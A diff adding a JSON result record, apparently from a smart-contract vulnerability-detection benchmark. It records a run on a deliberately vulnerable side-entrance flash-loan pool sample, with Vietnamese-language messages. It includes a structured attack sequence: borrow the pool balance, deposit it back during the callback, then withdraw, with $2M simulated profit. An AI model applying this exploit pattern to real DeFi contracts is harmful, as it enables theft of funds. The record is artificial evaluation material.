@@ -1,0 +1,138 @@
+{
+  "schema_version": 1,
+  "protocol_id": "rq3-heldout-v1",
+  "sample_id": "sideentrance/Vuln_SideEntrancePool.sol",
+  "dataset_version": "961130b4b17c",
+  "engine_version": "22ce12ecf497db269cf6da9acbcb0ec26217f6d7",
+  "mode": "G",
+  "seed": 1,
+  "budget_sequences": 3000,
+  "is_mock": false,
+  "status": "found",
+  "findings": [
+    {
+      "detector": "integer_overflow",
+      "rq1_class": "so_hoc",
+      "function": "deposit",
+      "line": 19,
+      "message": "phép add không kiểm tra tràn số (unchecked / unsafe_*)",
+      "confidence": "low",
+      "hints": {
+        "entrypoint": "deposit",
+        "target_var": "balances"
+      }
+    }
+  ],
+  "evidence": {
+    "oracle": "O1+O2",
+    "profit_usd": 2000000.0,
+    "victim_loss_usd": 2000000.0,
+    "oracle_reproduced": true,
+    "ground_truth_validated": false,
+    "replay_validation_status": "oracle_only",
+    "target_functions": [
+      "flashLoan",
+      "deposit",
+      "withdraw"
+    ],
+    "actions": [
+      {
+        "k": "callback",
+        "call": {
+          "fn": {
+            "$fn": {
+              "contract": "target",
+              "signature": "flashLoan(uint256)"
+            }
+          },
+          "args": [
+            {
+              "$tuple": [
+                "bal",
+                "ETH",
+                "target"
+              ]
+            }
+          ],
+          "value": {
+            "$tuple": [
+              "c",
+              {
+                "$int": "0"
+              }
+            ]
+          }
+        },
+        "amount": {
+          "$tuple": [
+            "bal",
+            "ETH",
+            "target"
+          ]
+        },
+        "queue": [
+          {
+            "k": "call",
+            "by": "agent",
+            "fn": {
+              "$fn": {
+                "contract": "target",
+                "signature": "deposit()"
+              }
+            },
+            "args": [],
+            "value": {
+              "$tuple": [
+                "loan"
+              ]
+            }
+          },
+          {
+            "k": "transfer",
+            "by": "agent",
+            "token": "ETH",
+            "to": "sybil",
+            "amount": {
+              "$tuple": [
+                "loan"
+              ]
+            }
+          }
+        ]
+      },
+      {
+        "k": "call",
+        "by": "agent",
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "withdraw()"
+          }
+        },
+        "args": [],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      }
+    ],
+    "trace": [
+      "agent gọi callback qua target.flashLoan(balance(ETH, target)): [agent: target.deposit() value=<số tiền vay>; agent: chuyển <số tiền vay> ETH → sybil]",
+      "agent: target.withdraw()"
+    ],
+    "poc_path": "rq3/results_v1_sync/poc/sideentrance__Vuln_SideEntrancePool__G_seed1.json"
+  },
+  "cost": {
+    "setup_seconds": 0.4061,
+    "static_seconds": 0.0238,
+    "dynamic_seconds": 7.835,
+    "total_seconds": 8.265,
+    "sequences_executed": 408,
+    "transactions_executed": 1548
+  },
+  "error": null
+}
